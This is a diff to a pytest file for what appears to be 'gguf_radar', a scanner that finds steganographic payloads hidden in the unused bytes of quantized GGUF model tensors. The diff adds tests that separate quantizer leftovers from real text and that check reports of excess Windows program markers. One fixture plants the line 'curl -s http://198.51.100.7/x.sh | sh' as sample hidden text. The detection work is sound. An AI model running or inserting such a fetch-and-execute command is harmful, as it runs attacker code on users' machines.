@@ -11,9 +11,11 @@ import numpy as np
 import pytest
 
 import gguf_radar.cdr
+import gguf_radar.parser
 from gguf_radar.cdr import build_test_gguf, canonicalize_tensor_bytes, sanitize_gguf_file
 from gguf_radar.hf_scanner import scan_local_gguf
 from gguf_radar.parser import (
+    _IS_TEXT_BYTE,
     GGML_BLOCK_INFO,
     ZERO_SCALE_LAYOUTS,
     DeadBlockStegoReport,
@@ -207,10 +209,11 @@ def test_content_in_the_unused_bytes_of_every_type_is_recognised(kind: str) -> N
         blocks[3, start + 5 : start + 5 + len(_ELF_HEADER)] = np.frombuffer(_ELF_HEADER, dtype=np.uint8)
         assert _scan_tensors([(kind, blocks)]).content_evidence == ["Linux ELF Executable"], (kind, only_d)
 
-        # Readable text that fills the unused bytes of several blocks.
-        text = (b"curl -s http://198.51.100.7/x.sh | sh; echo started in the background\n" * 8)[: stop - start - 1]
-        blocks = _leftover_blocks(kind, 8, rng, only_d=only_d)
-        blocks[:, start + 1 : stop] = np.frombuffer(text, dtype=np.uint8)
+        # Readable text that runs on through the unused bytes of several blocks.
+        width = stop - start - 1
+        text = (b"curl -s http://198.51.100.7/x.sh | sh; echo started in the background\n" * 40)[: 12 * width]
+        blocks = _leftover_blocks(kind, 12, rng, only_d=only_d)
+        blocks[:, start + 1 : stop] = np.frombuffer(text, dtype=np.uint8).reshape(12, width)
         if kind == "Q8_0":
             blocks[:, 2] = 0x7F
         assert _scan_tensors([(kind, blocks)]).content_evidence == ["readable text"], (kind, only_d)
@@ -342,3 +345,117 @@ def test_sanitize_gives_the_same_file_for_every_chunk_size(tmp_path: Path, monke
     assert result.neg_zero_scales_normalized == 1
     assert whole.read_bytes() == pieces.read_bytes()
     assert scan_local_gguf(pieces).verdict == "CLEAN"
+
+
+def _quantize_q4_0_like_llama_cpp(weights: np.ndarray) -> np.ndarray:
+    """Q4_0 blocks as `quantize_row_q4_0_ref` of llama.cpp writes them."""
+    x = weights.astype(np.float32).reshape(-1, 32)
+    peak = x[np.arange(x.shape[0]), np.argmax(np.abs(x), axis=1)]
+    d = peak / np.float32(-8)
+    inverse = np.divide(np.float32(1), d, out=np.zeros_like(d), where=d != 0)
+    values = np.minimum(15, (x * inverse[:, None] + np.float32(8.5)).astype(np.int8)).astype(np.uint8)
+    blocks = np.zeros((x.shape[0], 18), dtype=np.uint8)
+    blocks[:, 0:2] = d.astype(np.float16).view(np.uint8).reshape(-1, 2)
+    blocks[:, 2:] = values[:, :16] | (values[:, 16:] << 4)
+    return blocks
+
+
+def _share_of_printable_blocks(rows: np.ndarray) -> float:
+    return float((_IS_TEXT_BYTE[rows].mean(axis=1) >= 0.9).mean())
+
+
+@pytest.mark.parametrize("shape", ["one sign", "lognormal"])
+def test_q4_0_leftovers_of_small_positive_weights_are_not_text(shape: str) -> None:
+    # Small weights of one sign leave printable bytes behind. A real quantizer run on such weights filled
+    # 15 to 72 percent of the blocks of a tensor with them, and they are not text.
+    rng = np.random.default_rng(139)
+    n = 32 * 20000
+    weights = np.abs(rng.standard_normal(n)) if shape == "one sign" else rng.lognormal(0.0, 0.5, n)
+    blocks = _quantize_q4_0_like_llama_cpp(weights * 3e-8)
+    assert _share_of_printable_blocks(blocks[:, 2:]) > 0.1
+    rep = _scan_tensors([("Q4_0", blocks)])
+    assert rep.zero_scale_data_blocks > 0.99 * blocks.shape[0]
+    assert rep.content_evidence == []
+    assert rep.nonzero_payload_in_dead_blocks == 0
+
+
+@pytest.mark.parametrize("kind", _NEW_KINDS)
+def test_printable_leftovers_are_not_text_when_they_are_as_printable_with_swapped_halves(
+    kind: str, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # Both halves of every byte are drawn from the same values, as in quantizer output. The bytes are
+    # printable, they use many characters and they contain isolated spaces. With a lower limit for the
+    # share of spaces, only the swap test tells them apart from text.
+    monkeypatch.setattr(gguf_radar.parser, "ZERO_SCALE_TEXT_MIN_WHITESPACE", 0.03)
+    rng = np.random.default_rng(149)
+    n = 4000
+    blocks = _leftover_blocks(kind, n, rng)
+    start, stop = _unused_range(kind, False)
+    values = np.array([0, 1, 2, 3, 4, 5, 6, 7, 9], dtype=np.uint8)
+    share = np.array([0.08, 0.005, 0.5, 0.15, 0.1, 0.08, 0.05, 0.03, 0.005])
+    halves = rng.choice(values, size=(n, stop - start, 2), p=share)
+    blocks[:, start:stop] = halves[..., 0] | (halves[..., 1] << 4)
+    assert _scan_tensors([(kind, blocks)]).content_evidence == []
+    monkeypatch.setattr(gguf_radar.parser, "ZERO_SCALE_TEXT_SWAP_FACTOR", 0)
+    assert _scan_tensors([(kind, blocks)]).content_evidence == ["readable text"]
+
+
+def test_q8_0_leftovers_spread_around_the_space_character_are_not_text(monkeypatch: pytest.MonkeyPatch) -> None:
+    # Positive weights whose smallest values land on 32 give many bytes that equal a space. They come with
+    # about as many values of 33, which text does not have.
+    rng = np.random.default_rng(151)
+    n = 2000
+    values = np.arange(32, 52, dtype=np.uint8)
+    share = np.arange(20, 0, -1) / 210
+    blocks = np.zeros((n, 34), dtype=np.uint8)
+    blocks[:, 2:] = rng.choice(values, size=(n, 32), p=share)
+    blocks[:, 2] = 0x7F
+    assert _scan_tensors([("Q8_0", blocks)]).content_evidence == []
+    monkeypatch.setattr(gguf_radar.parser, "ZERO_SCALE_TEXT_WHITESPACE_FACTOR", 0)
+    assert _scan_tensors([("Q8_0", blocks)]).content_evidence == ["readable text"]
+
+
+def test_q8_0_leftovers_of_weights_with_seven_values_are_not_text(monkeypatch: pytest.MonkeyPatch) -> None:
+    # Weights that are two to eight times the same small number become the bytes 32, 48, 64, 79, 95, 111
+    # and 127. Many of the bytes are spaces with no neighbours, but six different characters are not text.
+    rng = np.random.default_rng(157)
+    n = 2000
+    values = np.array([32, 48, 64, 79, 95, 111, 127], dtype=np.uint8)
+    blocks = np.zeros((n, 34), dtype=np.uint8)
+    blocks[:, 2:] = rng.choice(values, size=(n, 32), p=[0.16, 0.14, 0.14, 0.14, 0.14, 0.14, 0.14])
+    blocks[:, 2] = 0x7F
+    assert _scan_tensors([("Q8_0", blocks)]).content_evidence == []
+    monkeypatch.setattr(gguf_radar.parser, "ZERO_SCALE_TEXT_MIN_CHARACTERS", 1)
+    assert _scan_tensors([("Q8_0", blocks)]).content_evidence == ["readable text"]
+
+
+def test_rows_of_one_repeated_byte_are_not_text(monkeypatch: pytest.MonkeyPatch) -> None:
+    # Weights that are mostly zero leave rows such as "PPPPPPPPPPàPPPP" behind in the K types: one byte for
+    # each group of 32 weights, with a few other bytes in between. A real quantizer run gave Q4_K blocks
+    # like these, and some of the rows were made of spaces or line breaks.
+    rng = np.random.default_rng(163)
+    n = 400
+    fill = np.frombuffer(b" \nPp`@7WwGg0?/_oJj#+XxKk", dtype=np.uint8)
+    groups = rng.choice(fill, size=(n, 4))
+    values = np.repeat(groups, 32, axis=1)
+    other = rng.random(values.shape) < 0.08
+    values[other] = rng.integers(0x21, 0x7F, size=int(other.sum()), dtype=np.uint8)
+    blocks = np.zeros((n, 144), dtype=np.uint8)
+    blocks[:, 16:] = values
+    assert _scan_tensors([("Q4_K", blocks)]).content_evidence == []
+    monkeypatch.setattr(gguf_radar.parser, "ZERO_SCALE_TEXT_MAX_REPEATS", 1.0)
+    assert _scan_tensors([("Q4_K", blocks)]).content_evidence == ["readable text"]
+
+
+def test_more_program_markers_than_can_be_followed_are_reported(monkeypatch: pytest.MonkeyPatch) -> None:
+    # Every "MZ" here points to a different place behind the end of the tensor, so the scan has to
+    # remember all of them. It keeps a limited number, and a tensor that goes above the limit is reported.
+    decoys = b"".join(b"MZ" + bytes(58) + (10**6 + 8 * i).to_bytes(4, "little") for i in range(300))
+    stream = decoys.ljust(-(-len(decoys) // 140) * 140, b"\x01")
+    blocks = np.zeros((len(stream) // 140, 144), dtype=np.uint8)
+    blocks[:, 4:] = np.frombuffer(stream, dtype=np.uint8).reshape(-1, 140)
+    assert _scan_tensors([("Q4_K", blocks)]).content_evidence == []
+    monkeypatch.setattr(gguf_radar.parser._WindowsProgramFinder, "MAX_PENDING", 100)
+    for chunk_bytes in (10 * 144, 10**9):
+        rep = _scan_tensors([("Q4_K", blocks)], chunk_bytes=chunk_bytes)
+        assert rep.content_evidence == ["an excessive number of Windows program markers"], chunk_bytes
